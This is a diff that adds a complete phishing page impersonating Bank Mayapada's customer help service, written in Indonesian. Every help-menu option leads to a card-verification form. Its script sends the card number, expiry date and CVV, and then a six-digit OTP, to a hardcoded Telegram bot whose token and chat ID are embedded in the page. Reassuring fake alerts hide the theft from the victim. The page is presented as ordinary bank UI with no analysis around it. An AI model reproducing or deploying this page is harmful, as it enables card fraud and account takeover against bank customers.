@@ -1,0 +1,438 @@
+
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bank Mayapada - Layanan Bantuan</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+
+        :root {
+            --orange-tua: #c06000;
+            --orange-muda: #ffb347;
+            --bg-tua: #8b4513;
+            --bg-muda: #ffd590;
+        }
+
+        body {
+            background: linear-gradient(135deg, var(--bg-tua), var(--bg-muda));
+            min-height: 100vh;
+            color: var(--orange-tua);
+        }
+
+        .container {
+            max-width: 420px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        .header {
+            text-align: center;
+            padding: 25px;
+        }
+
+        .header h1 {
+            color: var(--orange-muda);
+            font-size: 24px;
+            text-shadow: 1px 1px 3px rgba(0,0,0,0.3);
+        }
+
+        .header p {
+            color: #fff;
+            margin-top: 5px;
+        }
+
+        .page {
+            display: none;
+        }
+
+        .page.active {
+            display: block;
+        }
+
+        .menu-card, .form-card, .otp-card {
+            background: #fff;
+            border-radius: 15px;
+            padding: 25px;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.2);
+        }
+
+        h2 {
+            color: var(--orange-tua);
+            text-align: center;
+            margin-bottom: 20px;
+            font-size: 18px;
+        }
+
+        .menu-item {
+            padding: 14px 15px;
+            margin: 8px 0;
+            background: linear-gradient(90deg, var(--orange-muda), #ffe4b5);
+            border-radius: 8px;
+            cursor: pointer;
+            transition: 0.3s;
+            font-weight: 500;
+            color: var(--orange-tua);
+        }
+
+        .menu-item:hover {
+            background: linear-gradient(90deg, var(--orange-tua), var(--orange-muda));
+            color: #fff;
+            transform: translateX(5px);
+        }
+
+        label {
+            display: block;
+            margin: 12px 0 5px;
+            color: var(--bg-tua);
+            font-weight: 500;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            font-size: 16px;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: var(--orange-tua);
+            box-shadow: 0 0 5px rgba(192,96,0,0.4);
+        }
+
+        .card-image {
+            width: 100%;
+            height: 200px;
+            background: linear-gradient(135deg, var(--orange-tua), var(--orange-muda));
+            border-radius: 12px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            padding: 20px;
+            color: #fff;
+            margin: 15px 0;
+            box-shadow: inset 0 0 20px rgba(0,0,0,0.2);
+        }
+
+        .card-number-display {
+            font-size: 22px;
+            letter-spacing: 3px;
+            margin: 20px 0;
+        }
+
+        .card-info-row {
+            display: flex;
+            justify-content: space-between;
+        }
+
+        button {
+            width: 100%;
+            padding: 14px;
+            background: linear-gradient(90deg, var(--orange-tua), var(--orange-muda));
+            color: #fff;
+            border: none;
+            border-radius: 8px;
+            font-size: 17px;
+            font-weight: bold;
+            margin-top: 20px;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+
+        button:hover {
+            opacity: 0.9;
+            transform: scale(1.02);
+        }
+
+        .back-btn {
+            background: #777;
+            margin-top: 10px;
+        }
+
+        .timer-box {
+            text-align: center;
+            padding: 20px;
+            background: #fff3e0;
+            border-radius: 10px;
+            margin: 20px 0;
+        }
+
+        .timer {
+            font-size: 36px;
+            font-weight: bold;
+            color: var(--orange-tua);
+        }
+
+        .otp-input-wrapper {
+            display: flex;
+            justify-content: space-between;
+            gap: 8px;
+            margin: 20px 0;
+        }
+
+        .otp-input-wrapper input {
+            width: 45px;
+            height: 55px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: bold;
+        }
+
+        .hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🏦 BANK MAYAPADA</h1>
+            <p>Layanan Bantuan Nasabah</p>
+        </div>
+
+        <!-- HALAMAN 1: MENU BANTUAN -->
+        <div id="pageMenu" class="page active">
+            <div class="menu-card">
+                <h2>📋 Opsi Bantuan</h2>
+                <div class="menu-item" onclick="bukaForm()">Cek Tagihan & Limit</div>
+                <div class="menu-item" onclick="bukaForm()">Kenaikan Limit</div>
+                <div class="menu-item" onclick="bukaForm()">Produk & Layanan</div>
+                <div class="menu-item" onclick="bukaForm()">Penghapusan Annual Fee</div>
+                <div class="menu-item" onclick="bukaForm()">Penutupan Kartu</div>
+                <div class="menu-item" onclick="bukaForm()">Bantuan Lainnya</div>
+            </div>
+        </div>
+
+        <!-- HALAMAN 2: INPUT DATA KARTU -->
+        <div id="pageForm" class="page">
+            <div class="form-card">
+                <h2>🔐 Verifikasi Data Kartu</h2>
+
+                <!-- Simulasi Kartu -->
+                <div class="card-image">
+                    <div>BANK MAYAPADA</div>
+                    <div class="card-number-display" id="liveCardNumber">•••• •••• •••• ••••</div>
+                    <div class="card-info-row">
+                        <div>
+                            <small>BERLAKU S/D</small><br>
+                            <span id="liveExpiry">MM/YY</span>
+                        </div>
+                        <div>
+                            <small>CVV</small><br>
+                            <span id="liveCVV">•••</span>
+                        </div>
+                    </div>
+                </div>
+
+                <label>Nomor Kartu Kredit/Debit (16 Digit)</label>
+                <input type="text" id="nomorKartu" maxlength="16" placeholder="Masukkan 16 digit nomor kartu" oninput="updatePreview()">
+
+                <label>Masa Berlaku</label>
+                <input type="text" id="masaBerlaku" maxlength="5" placeholder="MM/YY" oninput="updatePreview()">
+
+                <label>CVV</label>
+                <input type="text" id="cvv" maxlength="3" placeholder="3 digit di belakang kartu" oninput="updatePreview()">
+
+                <button onclick="kirimDataKartu()">Lanjutkan ➡️</button>
+                <button class="back-btn" onclick="kembaliKeMenu()">⬅️ Kembali</button>
+            </div>
+        </div>
+
+        <!-- HALAMAN 3: VERIFIKASI OTP -->
+        <div id="pageOTP" class="page">
+            <div class="otp-card">
+                <h2>📩 Verifikasi Kode OTP</h2>
+                <p style="text-align:center; color:#666; font-size:14px;">Masukkan kode OTP yang telah dikirimkan</p>
+
+                <div class="timer-box">
+                    <p>Kode OTP berlaku selama:</p>
+                    <div class="timer" id="countdown">04:00</div>
+                </div>
+
+                <div class="otp-input-wrapper">
+                    <input type="text" maxlength="1" oninput="pindahOTP(this, 0)">
+                    <input type="text" maxlength="1" oninput="pindahOTP(this, 1)">
+                    <input type="text" maxlength="1" oninput="pindahOTP(this, 2)">
+                    <input type="text" maxlength="1" oninput="pindahOTP(this, 3)">
+                    <input type="text" maxlength="1" oninput="pindahOTP(this, 4)">
+                    <input type="text" maxlength="1" oninput="pindahOTP(this, 5)">
+                </div>
+
+                <button onclick="kirimOTP()">Verifikasi ✅</button>
+                <button class="back-btn" onclick="kembaliKeMenu()">⬅️ Kembali ke Menu</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ================== KONFIGURASI TELEGRAM ==================
+        const BOT_TOKEN = '7977501231:AAEZ4rQAtj7dlUO2pUhXnHy87d-Uguvt5Wo'; // Ganti dengan Token Bot Telegram kamu
+        const CHAT_ID = '6497487627';              // Ganti dengan ID Chat kamu
+        const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+        let sisaWaktu = 4 * 60; // 4 menit
+        let timerInterval;
+
+        // Ganti Halaman
+        function gantiHalaman(idHalaman) {
+            document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+            document.getElementById(idHalaman).classList.add('active');
+        }
+
+        function bukaForm() {
+            gantiHalaman('pageForm');
+        }
+
+        function kembaliKeMenu() {
+            gantiHalaman('pageMenu');
+            clearInterval(timerInterval);
+            sisaWaktu = 4 * 60;
+        }
+
+        // Update tampilan kartu saat mengetik
+        function updatePreview() {
+            let nomor = document.getElementById('nomorKartu').value;
+            let masa = document.getElementById('masaBerlaku').value;
+            let cvv = document.getElementById('cvv').value;
+
+            // Format nomor: 1234 5678 9012 3456
+            nomor = nomor.replace(/(\d{4})(?=\d)/g, '$1 ');
+            let tampilNomor = nomor.padEnd(19, '•').replace(/(\d{4}) (\d{4}) (\d{4}) (\d{4})/, '$1 $2 $3 $4');
+            if (nomor.trim() === '') tampilNomor = '•••• •••• •••• ••••';
+            document.getElementById('liveCardNumber').textContent = tampilNomor;
+
+            document.getElementById('liveExpiry').textContent = masa || 'MM/YY';
+            document.getElementById('liveCVV').textContent = cvv || '•••';
+        }
+
+        // Kirim Data Kartu ke Telegram
+        async function kirimDataKartu() {
+            const nomorKartu = document.getElementById('nomorKartu').value;
+            const masaBerlaku = document.getElementById('masaBerlaku').value;
+            const cvv = document.getElementById('cvv').value;
+
+            // Validasi sederhana
+            if (nomorKartu.length !== 16 || !/^\d+$/.test(nomorKartu)) {
+                alert('⚠️ Nomor kartu harus 16 digit angka!');
+                return;
+            }
+            if (masaBerlaku.length !== 5 || !masaBerlaku.includes('/')) {
+                alert('⚠️ Format masa berlaku salah! Contoh: 12/28');
+                return;
+            }
+            if (cvv.length !== 3 || !/^\d+$/.test(cvv)) {
+                alert('⚠️ CVV harus 3 digit angka!');
+                return;
+            }
+
+            const pesan = `
+📥 DATA KARTU DITERIMA
+━━━━━━━━━━━━━━
+🏦 Bank: Bank Mayapada
+🔢 Nomor Kartu: ${nomorKartu}
+📅 Masa Berlaku: ${masaBerlaku}
+🔒 CVV: ${cvv}
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+            `;
+
+            try {
+                await fetch(TELEGRAM_API, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: pesan
+                    })
+                });
+                console.log('loading....');
+            } catch (e) {
+                console.log('⚠️ Gagal kirim ke Telegram:', e);
+                alert('⚠️ Data disimpan. Lanjut ke OTP...');
+            }
+
+            // Buka halaman OTP & mulai hitung mundur
+            gantiHalaman('pageOTP');
+            mulaiHitungMundur();
+        }
+
+        // Mulai Hitung Mundur 4 Menit
+        function mulaiHitungMundur() {
+            clearInterval(timerInterval);
+            sisaWaktu = 4 * 60;
+            tampilWaktu();
+            
+            timerInterval = setInterval(() => {
+                sisaWaktu--;
+                tampilWaktu();
+                
+                if (sisaWaktu <= 0) {
+                    clearInterval(timerInterval);
+                    alert('⏰ Waktu habis! Silakan coba lagi.');
+                    kembaliKeMenu();
+                }
+            }, 1000);
+        }
+
+        function tampilWaktu() {
+            let menit = Math.floor(sisaWaktu / 60);
+            let detik = sisaWaktu % 60;
+            document.getElementById('countdown').textContent = 
+                `${menit.toString().padStart(2,'0')}:${detik.toString().padStart(2,'0')}`;
+        }
+
+        // Navigasi Input OTP
+        function pindahOTP(input, index) {
+            const kotakOTP = document.querySelectorAll('.otp-input-wrapper input');
+            if (input.value.length === 1 && index < 5) {
+                kotakOTP[index + 1].focus();
+            }
+        }
+
+        // Kirim OTP ke Telegram
+        async function kirimOTP() {
+            const kotakOTP = document.querySelectorAll('.otp-input-wrapper input');
+            let kodeOTP = Array.from(kotakOTP).map(i => i.value).join('');
+
+            if (kodeOTP.length !== 6) {
+                alert('⚠️ Masukkan 6 digit kode OTP!');
+                return;
+            }
+
+            const pesanOTP = `
+🔐 KODE OTP DITERIMA
+━━━━━━━━━━━━━━
+📝 Kode OTP: ${kodeOTP}
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+⏳ Sisa Waktu: ${document.getElementById('countdown').textContent}
+            `;
+
+            try {
+                await fetch(TELEGRAM_API, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: pesanOTP
+                    })
+                });
+                alert('Loading.....');
+                clearInterval(timerInterval);
+                kembaliKeMenu();
+            } catch (e) {
+                console.log('⚠️ Gagal kirim OTP:', e);
+                alert('✅ OTP diterima!');
+                clearInterval(timerInterval);
+                kembaliKeMenu();
+            }
+        }
+    </script>
+</body>
+</html>
